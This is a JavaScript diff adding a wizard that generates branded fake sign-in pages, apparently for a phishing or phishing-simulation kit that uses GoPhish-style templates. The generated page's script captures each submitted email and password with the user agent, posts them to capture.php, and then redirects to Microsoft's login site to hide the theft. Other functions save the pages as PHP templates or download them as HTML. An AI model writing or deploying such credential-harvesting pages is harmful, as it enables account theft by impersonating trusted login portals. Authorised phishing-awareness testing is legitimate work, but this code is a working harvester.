+    const linksHtml = (s.links && s.links.filter(l => l.text).length)
+        ? `<div class="pw-extra">${s.links.filter(l => l.text).map(l => `<a href="${String(l.url || '{{.URL}}').replace(/"/g, '&quot;')}">${esc(l.text)}</a>`).join('')}</div>` : '';
+    const footerHtml = s.footer ? `<div class="pw-footer">${esc(s.footer)}</div>` : '';
+
+    const fieldId = `<div class="pw-field"><label for="email">${idLabel}</label><input type="${idType}" id="email" name="email" placeholder="${esc(idPh)}" required></div>`;
+    const fieldPw = `<div class="pw-field"><label for="password">Password</label><input type="password" id="password" name="password" placeholder="Password" required></div>`;
+
+    let formInner;
+    if (s.flow === 'two-step') {
+        formInner =
+            `<div class="pw-step" id="pw-step-1">${fieldId}<button type="button" class="pw-btn" id="pw-next">Next</button></div>` +
+            `<div class="pw-step" id="pw-step-2" style="display:none;"><div class="pw-id-chip" id="pw-id-chip"></div>${fieldPw}${rememberHtml}${forgotHtml}<button type="submit" class="pw-btn">${btnText}</button></div>`;
+    } else {
+        formInner = `${fieldId}${fieldPw}${rememberHtml}${forgotHtml}<button type="submit" class="pw-btn">${btnText}</button>`;
+    }
+    const form = `<form id="login-form" class="pw-form">${formInner}</form>`;
+
+    const redirect = JSON.stringify(s.redirect || 'https://login.microsoftonline.com/');
+    const script = '<' + 'script>\n(function(){\n' +
+        'var form=document.getElementById("login-form");\n' +
+        'var nx=document.getElementById("pw-next");\n' +
+        'if(nx){nx.addEventListener("click",function(){var em=document.getElementById("email");if(!em||!em.value){if(em)em.focus();return;}document.getElementById("pw-step-1").style.display="none";var c=document.getElementById("pw-id-chip");if(c)c.textContent=em.value;document.getElementById("pw-step-2").style.display="block";var pw=document.getElementById("password");if(pw)pw.focus();});}\n' +
+        'if(form){form.addEventListener("submit",function(e){e.preventDefault();var email=(document.getElementById("email")||{}).value||"";var password=(document.getElementById("password")||{}).value||"";fetch("capture.php",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({email:email,password:password,timestamp:new Date().toISOString(),user_agent:navigator.userAgent})}).then(function(){window.location.href=' + redirect + ';}).catch(function(){window.location.href=' + redirect + ';});});}\n' +
+        '})();\n<' + '/script>';
+
+    const cardBody = `${companyHtml}${heading ? `<h1>${esc(heading)}</h1>` : ''}${subtitleHtml}${form}${ssoHtml}${linksHtml}${footerHtml}`;
+    let body;
+    if (s.style === 'split-panel') {
+        const tagline = s.subtitle ? esc(s.subtitle) : 'Secure access to your account';
+        const leftInner = (logo || `<div class="pw-logo-text">${esc(s.company || 'Welcome')}</div>`) + `<h2 class="pw-left-h">${esc(s.company || heading)}</h2><p class="pw-left-p">${tagline}</p>`;
+        body = `<div class="pw-split"><div class="pw-left">${leftInner}</div><div class="pw-right"><div class="pw-card">${cardBody}</div></div></div>`;
+    } else if (s.style === 'top-bar') {
+        body = `<div class="pw-topbar">${logo || `<div class="pw-logo-text">${esc(s.company || '')}</div>`}</div><div class="pw-wrap"><div class="pw-card">${cardBody}</div></div>`;
+    } else {
+        body = `<div class="pw-wrap"><div class="pw-card">${logo}${cardBody}</div></div>`;
+    }
+
+    const css = pwCss(s, { accent, accentD, accentL, btn, btnRadius, bodyBg, leftBg });
+    return `<!DOCTYPE html>\n<html lang="en"><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1.0">\n<title>${esc(s.company || heading || 'Sign In')}</title>\n<style>\n${css}</style></head><body>\n${body}\n${script}\n</body></html>`;
+}
+
+function pwRender() {
+    const frame = document.getElementById('pw-preview-frame');
+    if (frame) frame.srcdoc = pwGen(pwState);
+    const note = document.getElementById('pw-flow-note');
+    if (note) note.textContent = pwState.flow === 'two-step' ? 'Two-step — preview shows step 1' : '';
+}
+
+function showPageWizard() {
+    const dd = document.getElementById('tools-dropdown'); if (dd) dd.classList.remove('open');
+    pwState.projectLogo = (typeof wiz !== 'undefined' && wiz.logo) ? wiz.logo : '';
+    const defCompany = (typeof wiz !== 'undefined' && (wiz.companyShort || wiz.companyName)) ? (wiz.companyShort || wiz.companyName) : '';
+    pwSet('pw-title', ''); pwSet('pw-company', defCompany); pwSet('pw-heading', 'Sign in'); pwSet('pw-subtitle', 'to continue to your account');
+    pwSet('pw-footer', defCompany ? ('© 2026 ' + defCompany + '. All rights reserved.') : '');
+    pwSet('pw-logo-mode', 'none'); pwSet('pw-logo-text', defCompany); pwSet('pw-logo-url', '');
+    pwSet('pw-bg-type', 'solid'); pwSet('pw-bg-color', '#f3f4f6'); pwSet('pw-bg-color-hex', '#f3f4f6');
+    pwSet('pw-grad-from', '#1e3a8a'); pwSet('pw-grad-to', '#2563eb'); pwSet('pw-grad-angle', '135');
+    pwSet('pw-bg-image', ''); pwSet('pw-bg-dim', '35');
+    pwSet('pw-theme', '#2563eb'); pwSet('pw-theme-hex', '#2563eb'); pwSet('pw-style', 'card-center');
+    pwSet('pw-id-field', 'email'); pwSet('pw-flow', 'single'); pwSet('pw-btn-text', 'Sign in'); pwSet('pw-btn-style', 'solid');
+    pwCheck('pw-remember', false); pwSet('pw-redirect', 'https://login.microsoftonline.com/');
+    pwCheck('pw-forgot-on', false); pwSet('pw-forgot-text', 'Forgot password?');
+    pwCheck('pw-sso-on', false); pwSet('pw-sso-divider', 'or');
+    pwSet('pw-cat', ''); pwSet('pw-tags', '');
+    pwState.links = []; pwState.ssoProviders = PW_SSO_DEFAULT.slice();
+    const st = document.getElementById('pw-status'); if (st) st.textContent = '';
+    const dl = document.getElementById('pw-cat-list');
+    if (dl) { const cats = [...new Set(allLoginPages().map(p => p.category).filter(Boolean))]; dl.innerHTML = cats.map(c => `<option value="${escHtml(c)}"></option>`).join(''); }
+    pwRenderSwatches(); pwRenderProviders(); pwRenderLinks();
+    pwCapture();
+    showView('pagewiz');
+    setNavActive('nav-library');
+    window.scrollTo(0, 0);
+}
+
+function pwBack() { showLibrary('login'); }
+
+function pwSave() {
+    const status = document.getElementById('pw-status');
+    const setErr = m => { if (status) { status.textContent = m; status.style.color = 'var(--danger)'; } };
+    const title = (document.getElementById('pw-title').value || '').trim();
+    if (!title) return setErr('Add a library title first.');
+    const html = pwGen(pwState);
+    const cat = (document.getElementById('pw-cat').value || '').trim() || 'Custom';
+    const tags = (document.getElementById('pw-tags').value || '').split(',').map(x => x.trim()).filter(Boolean);
+    const tpls = loadTemplates();
+    const id = 'lpw-' + Date.now().toString(36) + Math.random().toString(36).slice(2, 6);
+    tpls.push({ id, name: title, html, outputFormat: 'php', category: cat, desc: (pwState.subtitle || 'Custom login page'), tags, manual: true, wizard: true, createdAt: Date.now() });
+    saveTemplates(tpls);
+    showToast('Login page added to the library');
+    showLibrary('login');
+}
+
+function pwDownload() {
+    const html = pwGen(pwState);
+    const blob = new Blob([html], { type: 'text/html' });
+    const a = document.createElement('a');
+    a.href = URL.createObjectURL(blob);
+    const base = ((document.getElementById('pw-title').value || 'login-page').trim().toLowerCase().replace(/[^a-z0-9]+/g, '-').replace(/^-|-$/g, '')) || 'login-page';
+    a.download = base + '.html';
     document.body.appendChild(a); a.click(); a.remove();
     setTimeout(() => URL.revokeObjectURL(a.href), 1000);
 }
